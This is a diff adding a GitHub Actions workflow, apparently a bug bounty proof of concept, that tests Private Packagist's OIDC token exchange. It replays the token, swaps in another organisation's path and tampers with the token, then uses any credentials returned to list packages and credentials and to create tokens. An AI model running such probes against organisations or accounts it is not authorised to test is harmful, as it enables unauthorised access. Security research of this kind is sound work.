@@ -1,0 +1,73 @@
+name: pp-oidc-exchange
+on: workflow_dispatch
+permissions:
+  id-token: write
+  contents: read
+jobs:
+  exchange:
+    runs-on: ubuntu-latest
+    steps:
+      - name: Exchange OIDC token with Private Packagist (bug bounty PoC, own test org)
+        run: |
+          set -u
+          ORG=bb-research-a; PKG=bb-bugbounty-packagist-poc/poc-pub
+          AUD=$(curl -s "https://packagist.com/api/oidc/audience/$ORG" | sed -E 's/.*"audience":"([^"]+)".*/\1/')
+          echo "aud=$AUD"
+          TOK=$(curl -s -H "Authorization: Bearer $ACTIONS_ID_TOKEN_REQUEST_TOKEN" "$ACTIONS_ID_TOKEN_REQUEST_URL&audience=$AUD" | sed -E 's/.*"value":"([^"]+)".*/\1/')
+          echo "oidc_token_len=${#TOK}"
+          python3 - "$TOK" "$ORG" "$PKG" <<'PY'
+          import sys, json, time, os, hmac, hashlib, base64, urllib.request, urllib.error, urllib.parse
+          tok, org, pkg = sys.argv[1], sys.argv[2], sys.argv[3]
+          def req(url, method="POST", body=None, auth=None):
+              h = {"User-Agent": "bb-research-poc", "Accept": "application/json"}
+              if auth: h["Authorization"] = auth
+              data = None
+              if body is not None:
+                  data = json.dumps(body).encode(); h["Content-Type"] = "application/json"
+              r = urllib.request.Request(url, data=data, headers=h, method=method)
+              try:
+                  resp = urllib.request.urlopen(r, timeout=40); return resp.status, resp.read().decode("utf-8", "replace")
+              except urllib.error.HTTPError as e:
+                  return e.code, e.read().decode("utf-8", "replace")
+          def red(s):
+              try:
+                  d = json.loads(s)
+                  for k in ("key", "secret"):
+                      if k in d: d[k] = "<len %d prefix %s>" % (len(d[k]), d[k][:8])
+                  return json.dumps(d)[:400]
+              except Exception:
+                  return s[:300]
+          base = "https://packagist.com/api/oidc/token-exchange/%s/%s" % (org, pkg)
+          s1, b1 = req(base, auth="Bearer " + tok)
+          print("exchange1:", s1, red(b1))
+          s2, b2 = req(base, auth="Bearer " + tok)
+          print("exchange2 (replay OIDC sama):", s2, red(b2))
+          s3, b3 = req("https://packagist.com/api/oidc/token-exchange/bb-research-b/%s" % pkg, auth="Bearer " + tok)
+          print("exchange3 (path org lain):", s3, red(b3))
+          s4, b4 = req(base, auth="Bearer " + tok[:-8] + "AAAAAAAA")
+          print("exchange4 (OIDC dimodifikasi):", s4, red(b4))
+          try:
+              d = json.loads(b1)
+          except Exception:
+              d = {}
+          if "key" in d and "secret" in d:
+              key, secret = d["key"], d["secret"]
+              def signed(method, path, body=None):
+                  ts = str(int(time.time())); cn = os.urandom(20).hex()
+                  params = {"timestamp": ts, "cnonce": cn, "key": key, "version": "2", "query": ""}
+                  if body is not None: params["body"] = json.dumps(body)
+                  items = sorted(params.items(), key=lambda p: p[0])
+                  sts = method + "\npackagist.com\n" + path + "\n" + "&".join(urllib.parse.quote(k, safe="") + "=" + urllib.parse.quote(v, safe="") for k, v in items)
+                  sig = base64.b64encode(hmac.new(secret.encode(), sts.encode(), hashlib.sha256).digest()).decode()
+                  return "PACKAGIST-HMAC-SHA256 Key=%s, Timestamp=%s, Cnonce=%s, Version=2, Signature=%s" % (key, ts, cn, sig)
+              s, b = req("https://packagist.com/api/packages/", "GET", auth=signed("GET", "/api/packages/"))
+              print("scope GET /api/packages/:", s, red(b))
+              s, b = req("https://packagist.com/api/teams/", "GET", auth=signed("GET", "/api/teams/"))
+              print("scope GET /api/teams/:", s, red(b))
+              s, b = req("https://packagist.com/api/tokens/", "POST", {"description": "bb-tp-scope", "access": "read", "teamId": 358295}, auth=signed("POST", "/api/tokens/", {"description": "bb-tp-scope", "access": "read", "teamId": 358295}))
+              print("scope POST /api/tokens/ (buat token):", s, red(b))
+              s, b = req("https://packagist.com/api/vendor-bundles/", "POST", {"name": "bb-tp-scope"}, auth=signed("POST", "/api/vendor-bundles/", {"name": "bb-tp-scope"}))
+              print("scope POST /api/vendor-bundles/:", s, red(b))
+              s, b = req("https://packagist.com/api/credentials/", "GET", auth=signed("GET", "/api/credentials/"))
+              print("scope GET /api/credentials/:", s, red(b))
+          PY
